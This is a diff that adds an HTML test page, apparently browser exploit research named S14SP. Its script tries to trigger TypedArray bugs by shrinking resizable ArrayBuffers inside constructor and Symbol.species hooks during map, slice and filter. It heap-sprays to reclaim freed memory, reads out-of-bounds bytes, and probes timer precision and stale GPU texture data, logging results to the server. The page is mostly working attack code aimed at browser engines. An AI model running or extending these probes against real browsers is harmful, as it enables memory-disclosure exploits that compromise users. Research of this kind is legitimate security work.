@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S14SP</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S14SP: Species/constructor/prototype TOCTOU ===");
+
+// === SA: constructor getter on TypedArray + map ===
+L("--- SA: constructor getter + map ---");
+try{
+  var rab = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta = new Float64Array(rab); // 32 elements
+  for(var i=0;i<32;i++) ta[i] = i * 1.1;
+
+  var shrunk = false;
+  Object.defineProperty(ta, 'constructor', {
+    get: function(){
+      if(!shrunk){
+        shrunk = true;
+        L("SA: constructor getter, shrinking 256->8");
+        rab.resize(8);
+      }
+      return Float64Array;
+    },
+    configurable: true
+  });
+
+  var mapped = ta.map(function(x){ return x; });
+  L("SA: mapped.length="+mapped.length);
+  if(mapped.length > 1){
+    for(var i=0;i<mapped.length;i++){
+      var expected = i * 1.1;
+      if(mapped[i] !== expected && !isNaN(mapped[i]) && mapped[i] !== 0){
+        L("SA: *** ["+i+"] unexpected: "+f2hex(mapped[i])+" ***");
+      }
+    }
+    var nanCount=0, zeroCount=0;
+    for(var i=1;i<mapped.length;i++){
+      if(isNaN(mapped[i])) nanCount++;
+      else if(mapped[i]===0) zeroCount++;
+    }
+    L("SA: NaN="+nanCount+" zero="+zeroCount+" (of "+(mapped.length-1)+")");
+  }
+}catch(e){L("SA: "+e.message);}
+
+// === SB: Symbol.species override + RAB shrink + slice ===
+L("--- SB: Symbol.species + slice ---");
+try{
+  var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta2 = new Uint8Array(rab2);
+  for(var i=0;i<256;i++) ta2[i] = 0xDD;
+
+  var speciesShrunk = false;
+  Object.defineProperty(ta2, 'constructor', {
+    get: function(){
+      var C = {};
+      C[Symbol.species] = function(len){
+        if(!speciesShrunk){
+          speciesShrunk = true;
+          L("SB: species constructor, len="+len+", shrinking 256->8");
+          rab2.resize(8);
+          // Spray to reclaim freed portion
+          for(var j=0;j<500;j++){
+            var tmp = new ArrayBuffer(256);
+            var tu = new Uint8Array(tmp);
+            for(var k=0;k<256;k++) tu[k] = 0xBE;
+          }
+        }
+        L("SB: creating Uint8Array("+len+")");
+        return new Uint8Array(len);
+      };
+      return C;
+    },
+    configurable: true
+  });
+
+  var sliced = ta2.slice(0, 256);
+  L("SB: sliced.length="+sliced.length);
+  if(sliced.length >= 256){
+    var ddCount=0, beCount=0, zeroCount=0, otherCount=0;
+    for(var i=0;i<sliced.length;i++){
+      if(sliced[i]===0xDD) ddCount++;
+      else if(sliced[i]===0xBE) beCount++;
+      else if(sliced[i]===0) zeroCount++;
+      else otherCount++;
+    }
+    L("SB: 0xDD="+ddCount+" 0xBE="+beCount+" zero="+zeroCount+" other="+otherCount);
+    if(beCount>0) L("SB: *** SPRAY DATA IN SLICE ***");
+    if(otherCount>0){
+      L("SB: *** UNKNOWN DATA ***");
+      for(var i=0;i<sliced.length;i++){
+        if(sliced[i]!==0xDD && sliced[i]!==0xBE && sliced[i]!==0){
+          var hex="";
+          for(var j=Math.max(0,i);j<Math.min(sliced.length,i+16);j++) hex+=hexbyte(sliced[j]);
+          L("SB: offset "+i+": "+hex);
+          break;
+        }
+      }
+    }
+  }
+}catch(e){L("SB: "+e.message);}
+
+// === SC: Symbol.species + filter (which iterates past bounds) ===
+L("--- SC: Symbol.species + filter ---");
+try{
+  var rab3 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta3 = new Float64Array(rab3); // 32 elements
+  for(var i=0;i<32;i++) ta3[i] = i + 0.5;
+
+  var filterSpeciesShrunk = false;
+  Object.defineProperty(ta3, 'constructor', {
+    get: function(){
+      var C = {};
+      C[Symbol.species] = function(len){
+        if(!filterSpeciesShrunk){
+          filterSpeciesShrunk = true;
+          L("SC: species in filter, len="+len+", shrinking 256->8");
+          rab3.resize(8);
+        }
+        return new Float64Array(len);
+      };
+      return C;
+    },
+    configurable: true
+  });
+
+  var filtered = ta3.filter(function(val){ return true; });
+  L("SC: filtered.length="+filtered.length);
+  for(var i=0;i<filtered.length;i++){
+    if(!isNaN(filtered[i]) && filtered[i] !== 0 && filtered[i] !== i + 0.5){
+      L("SC: *** ["+i+"] unexpected: "+f2hex(filtered[i])+" ***");
+    }
+  }
+}catch(e){L("SC: "+e.message);}
+
+// === SD: requestAnimationFrame timestamp precision ===
+L("--- SD: rAF timestamp precision ---");
+try{
+  var rafTimes = [];
+  var rafCount = 0;
+  function rafLoop(ts){
+    rafTimes.push(ts);
+    rafCount++;
+    if(rafCount < 30) requestAnimationFrame(rafLoop);
+    else{
+      var diffs = [];
+      for(var i=1;i<rafTimes.length;i++){
+        diffs.push(rafTimes[i] - rafTimes[i-1]);
+      }
+      diffs.sort(function(a,b){return a-b;});
+      L("SD: rAF timestamps collected: "+rafTimes.length);
+      L("SD: first 3: "+rafTimes.slice(0,3).map(function(t){return t.toFixed(6);}).join(", "));
+      L("SD: min delta="+diffs[0].toFixed(6)+"ms");
+      L("SD: max delta="+diffs[diffs.length-1].toFixed(6)+"ms");
+      // Check fractional precision
+      var hasFraction = false;
+      for(var i=0;i<rafTimes.length;i++){
+        if(rafTimes[i] % 1 !== 0){ hasFraction = true; break; }
+      }
+      L("SD: has sub-ms precision: "+hasFraction);
+      if(hasFraction) L("SD: *** rAF HAS HIGH-RES TIMESTAMPS ***");
+      testSE();
+    }
+  }
+  requestAnimationFrame(rafLoop);
+}catch(e){L("SD: "+e.message); testSE();}
+
+function testSE(){
+// === SE: Date.now() precision ===
+L("--- SE: Date.now precision ---");
+try{
+  var dateTimes = [];
+  for(var i=0;i<100;i++) dateTimes.push(Date.now());
+  var dateDiffs = [];
+  for(var i=1;i<dateTimes.length;i++){
+    var d = dateTimes[i] - dateTimes[i-1];
+    if(d > 0) dateDiffs.push(d);
+  }
+  dateDiffs.sort(function(a,b){return a-b;});
+  L("SE: Date.now min delta="+dateDiffs[0]+"ms");
+  L("SE: unique timestamps="+new Set(dateTimes).size+" of "+dateTimes.length);
+}catch(e){L("SE: "+e.message);}
+
+// === SF: Canvas2D filter property ===
+L("--- SF: Canvas2D filter ---");
+try{
+  var c = document.createElement("canvas");
+  c.width=64; c.height=64;
+  var ctx = c.getContext("2d");
+  L("SF: ctx.filter="+ctx.filter);
+  if(ctx.filter !== undefined){
+    L("SF: Canvas2D filter property EXISTS");
+    ctx.filter = "blur(5px)";
+    L("SF: after set blur: filter="+ctx.filter);
+    ctx.fillStyle = "red";
+    ctx.fillRect(0,0,64,64);
+    var pd = ctx.getImageData(0,0,64,64);
+    var nz=0;
+    for(var i=0;i<pd.data.length;i+=4) if(pd.data[i]>0) nz++;
+    L("SF: filtered red pixels="+nz+"/"+((pd.data.length/4)|0));
+
+    // Test with SVG filter reference
+    ctx.filter = "url(#nonexistent)";
+    L("SF: url filter set: "+ctx.filter);
+
+    // Test brightness — might trigger different code path
+    ctx.filter = "brightness(2)";
+    ctx.drawImage(c, 0, 0); // draw self
+    L("SF: brightness filter applied");
+
+    ctx.filter = "none";
+  }else{
+    L("SF: Canvas2D filter NOT available");
+  }
+}catch(e){L("SF: "+e.message);}
+
+// === SG: GPU texture reuse ===
+L("--- SG: GPU texture reuse ---");
+try{
+  // Create many canvases, fill with data, destroy
+  for(var round=0;round<5;round++){
+    var canvases = [];
+    for(var i=0;i<20;i++){
+      var cc = document.createElement("canvas");
+      cc.width=256; cc.height=256;
+      var cx = cc.getContext("2d");
+      cx.fillStyle = "rgb("+(round*50)+","+(i*12)+",128)";
+      cx.fillRect(0,0,256,256);
+      // Force pixel readback to ensure GPU upload
+      cx.getImageData(0,0,1,1);
+      canvases.push(cc);
+    }
+    // Destroy
+    for(var i=0;i<canvases.length;i++){
+      canvases[i].width=0; canvases[i].height=0;
+    }
+    canvases = null;
+  }
+
+  // Now create new canvas — might reuse GPU texture
+  var fresh = document.createElement("canvas");
+  fresh.width=256; fresh.height=256;
+  var fctx = fresh.getContext("2d");
+  // Don't draw — just read
+  var fpd = fctx.getImageData(0,0,256,256);
+  var stale=0;
+  for(var i=0;i<fpd.data.length;i+=4){
+    if(fpd.data[i]!==0||fpd.data[i+1]!==0||fpd.data[i+2]!==0||fpd.data[i+3]!==0) stale++;
+  }
+  L("SG: fresh 256x256 stale pixels="+stale);
+  if(stale>0) L("SG: *** GPU TEXTURE STALE DATA ***");
+}catch(e){L("SG: "+e.message);}
+
+// === SH: createConicGradient + DOMMatrix ===
+L("--- SH: createConicGradient + DOMMatrix ---");
+try{
+  var c2 = document.createElement("canvas");
+  c2.width=64; c2.height=64;
+  var ctx2 = c2.getContext("2d");
+
+  // Check createConicGradient
+  if(ctx2.createConicGradient){
+    L("SH: createConicGradient EXISTS");
+    var cg = ctx2.createConicGradient(0, 32, 32);
+    cg.addColorStop(0, "red");
+    cg.addColorStop(0.5, "blue");
+    cg.addColorStop(1, "red");
+    ctx2.fillStyle = cg;
+    ctx2.fillRect(0,0,64,64);
+    L("SH: conic gradient rendered");
+  }else{
+    L("SH: createConicGradient NOT available");
+  }
+
+  // DOMMatrix check
+  if(typeof DOMMatrix !== 'undefined'){
+    L("SH: DOMMatrix exists");
+    var m = new DOMMatrix([1,0,0,1,0,0]);
+    L("SH: DOMMatrix: a="+m.a+" b="+m.b+" c="+m.c+" d="+m.d+" e="+m.e+" f="+m.f);
+    // Try to get internal state
+    L("SH: toString="+m.toString());
+    L("SH: is2D="+m.is2D+" isIdentity="+m.isIdentity);
+
+    // Multiply chain — check precision
+    var m2 = new DOMMatrix();
+    for(var i=0;i<100;i++) m2 = m2.multiply(new DOMMatrix([1.0001,0,0,1.0001,0.01,0.01]));
+    L("SH: 100x multiply: a="+m2.a+" e="+m2.e);
+  }else{
+    L("SH: DOMMatrix NOT available");
+  }
+
+  // Check roundRect
+  if(ctx2.roundRect){
+    L("SH: roundRect EXISTS");
+  }else{
+    L("SH: roundRect NOT available");
+  }
+
+  // Check fontKerning
+  L("SH: fontKerning="+ctx2.fontKerning);
+  L("SH: textRendering="+ctx2.textRendering);
+  L("SH: letterSpacing="+ctx2.letterSpacing);
+  L("SH: wordSpacing="+ctx2.wordSpacing);
+  L("SH: fontStretch="+ctx2.fontStretch);
+  L("SH: fontVariantCaps="+ctx2.fontVariantCaps);
+  L("SH: direction="+ctx2.direction);
+}catch(e){L("SH: "+e.message);}
+
+S("DONE");
+L("=== S14SP DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s14sp"}');}catch(e){}
+}
+}
+</script>
+</body>
+</html>
